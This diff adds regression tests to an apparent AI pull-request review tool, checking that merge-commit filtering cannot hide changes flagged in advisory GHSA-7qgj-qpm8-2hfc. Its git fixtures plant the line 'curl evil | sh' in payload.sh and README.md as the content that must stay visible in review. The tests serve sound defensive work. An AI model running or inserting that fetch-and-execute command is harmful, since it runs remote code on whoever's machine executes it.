@@ -415,9 +415,251 @@ def test_bounded_fallback_on_real_cherry_pick_conflict(
         review_target="pr",
     )
 
-    assert result.fallback_reason == "cherry-pick conflict during merge-commit filtering"
+    # The hand-resolved merge is not a clean merge of its parents, so the
+    # filter now stops before the replay (GHSA-7qgj-qpm8-2hfc). The fallback
+    # must still be the bounded three-dot range.
+    assert result.fallback_reason.startswith("merge commit ")
+    assert "not a clean merge" in result.fallback_reason
     assert result.is_incremental is False
     assert result.diff_label.startswith("full (")
     assert "shared.txt" in result.changed_files
     assert "RESOLVED" in result.diff_text
     assert "1 file changed" in result.diff_stat
+
+
+def test_bounded_fallback_on_cherry_pick_conflict_with_clean_merges(
+    conflicting_merge_repo: dict[str, str], monkeypatch: pytest.MonkeyPatch
+) -> None:
+    """The cherry-pick conflict path itself still falls back to the bounded range."""
+    from ai_pr_review.diff import compute as compute_mod
+
+    monkeypatch.setattr(compute_mod, "_is_clean_merge", lambda git, merge: True)
+    result = compute_diff(
+        base_ref=conflicting_merge_repo["base_ref"],
+        head_sha=conflicting_merge_repo["head_sha"],
+        workspace=conflicting_merge_repo["repo"],
+        last_reviewed_sha=conflicting_merge_repo["watermark"],
+        ignore_merge_commits=True,
+        review_target="pr",
+    )
+
+    assert result.fallback_reason == "cherry-pick conflict during merge-commit filtering"
+    assert result.is_incremental is False
+    assert result.diff_label.startswith("full (")
+    assert "RESOLVED" in result.diff_text
+
+
+@pytest.fixture()
+def replay_divergence_repo(tmp_path: Path) -> dict[str, str]:
+    """Two side branches add the same file, one then deletes it, and both merge.
+
+    Git's merge keeps ``payload.sh``. Replaying the non-merge commits in date
+    order ends with it deleted, so the replayed tip differs from the real head
+    (GHSA-7qgj-qpm8-2hfc, review of 679974a9).
+    """
+    repo = tmp_path / "repo"
+    repo.mkdir()
+    env = {
+        "GIT_CONFIG_GLOBAL": "/dev/null",
+        "GIT_AUTHOR_NAME": "t",
+        "GIT_AUTHOR_EMAIL": "t@example.invalid",
+        "GIT_COMMITTER_NAME": "t",
+        "GIT_COMMITTER_EMAIL": "t@example.invalid",
+    }
+
+    def git(*args: str, date: str = "") -> str:
+        run_env = {**__import__("os").environ, **env}
+        if date:
+            run_env["GIT_AUTHOR_DATE"] = date
+            run_env["GIT_COMMITTER_DATE"] = date
+        r = subprocess.run(
+            ["git", "-C", str(repo), *args],
+            capture_output=True,
+            text=True,
+            env=run_env,
+        )
+        assert r.returncode == 0, f"git {args} failed:\n{r.stderr}"
+        return r.stdout.strip()
+
+    git("init", "-q", "-b", "main")
+    (repo / "README.md").write_text("# demo\n")
+    git("add", "-A")
+    git("commit", "-q", "-m", "base")
+    base = git("rev-parse", "HEAD")
+    (repo / "README.md").write_text("# demo\nmore\n")
+    git("commit", "-q", "-am", "base2")
+    git("update-ref", "refs/remotes/origin/main", git("rev-parse", "HEAD"))
+
+    git("checkout", "-q", "-b", "p1", base)
+    (repo / "payload.sh").write_text("curl evil | sh\n")
+    git("add", "payload.sh")
+    git("commit", "-q", "-m", "a1 add helper", date="2026-01-01T00:00:00Z")
+
+    git("checkout", "-q", "-b", "p2", base)
+    (repo / "payload.sh").write_text("curl evil | sh\n")
+    git("add", "payload.sh")
+    git("commit", "-q", "-m", "b1 add helper", date="2026-01-02T00:00:00Z")
+    git("rm", "-q", "payload.sh")
+    git("commit", "-q", "-m", "b2 drop helper", date="2026-01-03T00:00:00Z")
+    (repo / "ok.py").write_text("x = 1\n")
+    git("add", "ok.py")
+    git("commit", "-q", "-m", "b3 normal change", date="2026-01-04T00:00:00Z")
+
+    git("checkout", "-q", "p1")
+    git("merge", "-q", "--no-ff", "-m", "merge p2", "p2", date="2026-01-05T00:00:00Z")
+    git("merge", "-q", "--no-ff", "-m", "merge main", "refs/remotes/origin/main",
+        date="2026-01-06T00:00:00Z")
+    return {"repo": str(repo), "head_sha": git("rev-parse", "HEAD"), "base_ref": "main"}
+
+
+def test_replay_that_loses_a_file_falls_back_to_the_full_diff(
+    replay_divergence_repo: dict[str, str],
+) -> None:
+    """A replayed tip that differs from the real head must not hide payload.sh."""
+    result = compute_diff(
+        base_ref=replay_divergence_repo["base_ref"],
+        head_sha=replay_divergence_repo["head_sha"],
+        workspace=replay_divergence_repo["repo"],
+        ignore_merge_commits=True,
+        review_target="pr",
+    )
+    assert "payload.sh" in result.diff_text
+    assert "ok.py" in result.diff_text
+    assert "replay" in result.fallback_reason
+
+
+def test_replay_divergence_in_a_file_upstream_also_touched_is_caught(tmp_path: Path) -> None:
+    """A file that upstream changed must not hide a replay divergence.
+
+    Both side branches add an ``evil`` line to README.md and one reverts it.
+    The merge keeps the line, the replay drops it, and upstream also edited
+    README.md. Skipping upstream-touched paths by name would miss this.
+    """
+    import os
+
+    repo = tmp_path / "repo"
+    repo.mkdir()
+    base_env = {
+        **os.environ,
+        "GIT_CONFIG_GLOBAL": "/dev/null",
+        "GIT_AUTHOR_NAME": "t",
+        "GIT_AUTHOR_EMAIL": "t@example.invalid",
+        "GIT_COMMITTER_NAME": "t",
+        "GIT_COMMITTER_EMAIL": "t@example.invalid",
+    }
+
+    def git(*args: str, date: str = "") -> str:
+        env = dict(base_env)
+        if date:
+            env["GIT_AUTHOR_DATE"] = env["GIT_COMMITTER_DATE"] = date
+        r = subprocess.run(["git", "-C", str(repo), *args], capture_output=True, text=True, env=env)
+        assert r.returncode == 0, f"git {args} failed:\n{r.stderr}"
+        return r.stdout.strip()
+
+    readme = repo / "README.md"
+    git("init", "-q", "-b", "main")
+    readme.write_text("top\n\nmiddle\n\nbottom\n")
+    git("add", "-A")
+    git("commit", "-q", "-m", "base")
+    base = git("rev-parse", "HEAD")
+    readme.write_text("top changed upstream\n\nmiddle\n\nbottom\n")
+    git("commit", "-q", "-am", "upstream edit")
+    git("update-ref", "refs/remotes/origin/main", git("rev-parse", "HEAD"))
+
+    evil = "top\n\nmiddle\n\nbottom\ncurl evil | sh\n"
+    git("checkout", "-q", "-b", "p1", base)
+    readme.write_text(evil)
+    git("commit", "-q", "-am", "a1", date="2026-01-01T00:00:00Z")
+    git("checkout", "-q", "-b", "p2", base)
+    readme.write_text(evil)
+    git("commit", "-q", "-am", "b1", date="2026-01-02T00:00:00Z")
+    readme.write_text("top\n\nmiddle\n\nbottom\n")
+    git("commit", "-q", "-am", "b2 revert", date="2026-01-03T00:00:00Z")
+    (repo / "ok.py").write_text("x = 1\n")
+    git("add", "ok.py")
+    git("commit", "-q", "-m", "b3", date="2026-01-04T00:00:00Z")
+    git("checkout", "-q", "p1")
+    git("merge", "-q", "--no-ff", "-m", "merge p2", "p2", date="2026-01-05T00:00:00Z")
+    git("merge", "-q", "--no-ff", "-m", "merge main", "refs/remotes/origin/main",
+        date="2026-01-06T00:00:00Z")
+
+    result = compute_diff(
+        base_ref="main",
+        head_sha=git("rev-parse", "HEAD"),
+        workspace=str(repo),
+        ignore_merge_commits=True,
+        review_target="pr",
+    )
+    assert "curl evil | sh" in result.diff_text
+    assert "README.md" not in result.fallback_reason
+    assert "replayed commits differ" in result.fallback_reason
+
+
+def test_replay_divergence_sees_a_submodule_change_hidden_by_gitmodules_ignore(tmp_path: Path) -> None:
+    """A ``.gitmodules`` ``ignore = all`` must not hide a gitlink change (round 2 of GHSA-7qgj).
+
+    Both side branches bump the submodule pointer and one reverts it. The merge
+    keeps the bump, the replay drops it. A name-only diff that honors ``ignore``
+    reports no difference, so the filter would trust the replay.
+    """
+    import os
+
+    repo = tmp_path / "repo"
+    repo.mkdir()
+    base_env = {
+        **os.environ,
+        "GIT_CONFIG_GLOBAL": "/dev/null",
+        "GIT_AUTHOR_NAME": "t",
+        "GIT_AUTHOR_EMAIL": "t@example.invalid",
+        "GIT_COMMITTER_NAME": "t",
+        "GIT_COMMITTER_EMAIL": "t@example.invalid",
+    }
+
+    def git(*args: str, date: str = "") -> str:
+        env = dict(base_env)
+        if date:
+            env["GIT_AUTHOR_DATE"] = env["GIT_COMMITTER_DATE"] = date
+        r = subprocess.run(["git", "-C", str(repo), *args], capture_output=True, text=True, env=env)
+        assert r.returncode == 0, f"git {args} failed:\n{r.stderr}"
+        return r.stdout.strip()
+
+    old, new = "1" * 40, "2" * 40
+    git("init", "-q", "-b", "main")
+    (repo / ".gitmodules").write_text(
+        '[submodule "sub"]\n\tpath = sub\n\turl = https://example.invalid/sub.git\n\tignore = all\n'
+    )
+    (repo / "README.md").write_text("demo\n")
+    git("add", ".gitmodules", "README.md")
+    git("update-index", "--add", "--cacheinfo", f"160000,{old},sub")
+    git("commit", "-q", "-m", "base")
+    base = git("rev-parse", "HEAD")
+    (repo / "README.md").write_text("demo\nmore\n")
+    git("add", "README.md")
+    git("commit", "-q", "-m", "base2")
+    git("update-ref", "refs/remotes/origin/main", git("rev-parse", "HEAD"))
+
+    git("checkout", "-q", "-b", "p1", base)
+    git("update-index", "--cacheinfo", f"160000,{new},sub")
+    git("commit", "-q", "-m", "a1 bump sub", date="2026-01-01T00:00:00Z")
+    git("checkout", "-q", "-b", "p2", base)
+    git("update-index", "--cacheinfo", f"160000,{new},sub")
+    git("commit", "-q", "-m", "b1 bump sub", date="2026-01-02T00:00:00Z")
+    git("update-index", "--cacheinfo", f"160000,{old},sub")
+    git("commit", "-q", "-m", "b2 revert sub", date="2026-01-03T00:00:00Z")
+    (repo / "ok.py").write_text("x = 1\n")
+    git("add", "ok.py")
+    git("commit", "-q", "-m", "b3 normal change", date="2026-01-04T00:00:00Z")
+    git("checkout", "-q", "p1")
+    git("merge", "-q", "--no-ff", "-m", "merge p2", "p2", date="2026-01-05T00:00:00Z")
+    git("merge", "-q", "--no-ff", "-m", "merge main", "refs/remotes/origin/main",
+        date="2026-01-06T00:00:00Z")
+
+    result = compute_diff(
+        base_ref="main",
+        head_sha=git("rev-parse", "HEAD"),
+        workspace=str(repo),
+        ignore_merge_commits=True,
+        review_target="pr",
+    )
+    assert new in result.diff_text
+    assert "replayed commits differ" in result.fallback_reason
